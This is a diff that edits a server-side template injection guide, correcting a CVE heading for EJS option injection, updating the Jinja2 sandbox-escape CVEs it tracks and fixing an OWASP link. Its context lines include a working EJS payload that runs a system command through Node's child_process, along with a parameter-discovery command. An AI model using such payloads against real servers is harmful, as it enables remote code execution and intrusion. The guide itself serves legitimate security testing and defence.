@@ -337,7 +337,7 @@ Logic-less by design; RCE requires prototype pollution or unsafe helpers:
 <%= global.constructor.constructor('return process.mainModule.require("child_process").execSync("id").toString()')() %>
 ```
 
-Prototype pollution via `outputFunctionName`:
+`view options` injection via `outputFunctionName` (CVE-2022-29078, EJS before 3.1.7; Express passes request data into render options):
 
 ```http
 POST /render HTTP/1.1
@@ -587,7 +587,7 @@ ERB:
 - Disable `{php}` in Smarty, `compileDebug` in EJS, SpEL preprocessing in Thymeleaf.
 - Run apps with minimal privileges, seccomp/AppArmor, read-only root filesystems.
 - WAF rules as defense-in-depth (see section 6 for bypass techniques).
-- Track CVEs: CVE-2024-22195 (Jinja2 xmlattr bypass), CVE-2024-46507 (Yeti RCE).
+- Track CVEs: Jinja2 sandbox escapes CVE-2024-56326 (fixed in 3.1.5) and CVE-2025-27516 (fixed in 3.1.6).
 
 ---
 
@@ -643,5 +643,5 @@ arjun -u http://target.example.com/page --stable
 - Jinja2 Sandbox: https://jinja.palletsprojects.com/en/3.1.x/sandbox/
 - Spring SpEL: https://docs.spring.io/spring-framework/reference/core/expressions.html
 - Freemarker Security: https://freemarker.apache.org/docs/app_faq.html#faq_template_uploading_security
-- OWASP SSTI Testing: https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Tests/07-Input_Validation_Testing/18-Testing_for_Server-side_Template_Injection
+- OWASP SSTI Testing: https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/18-Testing_for_Server-side_Template_Injection
 - CWE-1336: https://cwe.mitre.org/data/definitions/1336.html
